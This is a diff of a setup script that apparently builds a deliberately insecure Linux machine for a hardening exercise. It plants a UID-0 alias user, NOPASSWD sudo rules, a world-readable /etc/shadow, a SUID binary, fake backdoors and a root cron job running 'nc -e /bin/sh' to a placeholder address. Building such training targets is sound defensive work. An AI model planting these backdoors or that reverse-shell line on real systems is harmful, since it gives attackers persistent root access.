@@ -21,7 +21,8 @@ echo "alice:TestStrong!2026#9" | chpasswd -c SHA512 || true
 echo "bob:TestStrong!2026#9" | chpasswd -c SHA512 || true
 echo "badguy:weakpass" | chpasswd -c SHA512 || true
 usermod -aG sudo alice
-usermod -aG sudo,adm bob
+usermod -g sudo bob
+usermod -aG adm bob
 # UID-0 alias
 useradd -M -o -u 0 -g 0 -s /bin/bash shadowroot || true
 # System account with shell
@@ -57,7 +58,10 @@ EOF
 cat > /etc/sudoers.d/badrule <<'EOF'
 alice ALL=(ALL) NOPASSWD: ALL
 EOF
-chmod 440 /etc/sudoers.d/README /etc/sudoers.d/badrule
+cat > /etc/sudoers.d/uidrule <<EOF
+#$(id -u bob) ALL=(ALL) NOPASSWD: ALL
+EOF
+chmod 440 /etc/sudoers.d/README /etc/sudoers.d/badrule /etc/sudoers.d/uidrule
 
 # 4. Insecure permissions
 chmod 644 /etc/shadow
@@ -96,7 +100,13 @@ cat > /etc/samba/smb.conf <<'EOF'
 EOF
 
 # 7. Apache2, PHP, Dovecot, Roundcube, PostgreSQL, Postfix
-mkdir -p /etc/apache2/conf-enabled /etc/apache2/conf-available /etc/php/8.1/apache2 /etc/dovecot/conf.d /var/www/html/config /var/www/html/installer /etc/postgresql/14/main
+mkdir -p /etc/apache2/conf-enabled /etc/apache2/conf-available /etc/apache2/sites-available /etc/apache2/sites-enabled /etc/php/8.1/apache2 /etc/dovecot/conf.d /var/www/html/config /var/www/html/installer /etc/postgresql/14/main
+cat > /etc/apache2/sites-available/000-default.conf <<'EOF'
+<Directory /var/www/html>
+  Options +Indexes
+</Directory>
+EOF
+ln -sf /etc/apache2/sites-available/000-default.conf /etc/apache2/sites-enabled/000-default.conf
 cat > /etc/apache2/conf-available/security.conf <<'EOF'
 ServerTokens Full
 ServerSignature On
@@ -131,17 +141,28 @@ cat > /etc/postgresql/14/main/postgresql.conf <<'EOF'
 listen_addresses = '*'
 EOF
 
-# 8. APT Kali repo trap
+# 8. APT Kali repo trap (legacy .list + DEB822 .sources)
 printf '\ndeb http://http.kali.org/kali kali-rolling main non-free contrib\n' >> /etc/apt/sources.list
+cat > /etc/apt/sources.list.d/evil-kali.sources <<'EOF'
+Types: deb
+URIs: http://http.kali.org/kali
+Suites: kali-rolling
+Components: main
+EOF
 
-# 9. Backdoors, hidden script, crontab, /etc/hosts (with README-whitelisted host)
+# 9. Backdoors, hidden script, unowned SUID, crontab, /etc/hosts (with README-whitelisted host), media
 printf '#!/bin/sh\necho evil\n' > /usr/bin/fakebackdoor
 chmod 755 /usr/bin/fakebackdoor
+cp /bin/true /usr/local/bin/renamedshell
+chmod 4755 /usr/local/bin/renamedshell
 printf 'print("enum")\n' > /home/bob/.hak.py
+printf 'fake-mp3\n' > /home/bob/secret.mp3
+chown bob:bob /home/bob/secret.mp3
 cat > /etc/crontab <<'EOF'
 SHELL=/bin/sh
 PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
 * * * * * root fakebackdoor
+* * * * * root nc -e /bin/sh 1.2.3.4 4444
 EOF
 chmod 644 /etc/crontab
 cat > /etc/hosts <<'EOF'
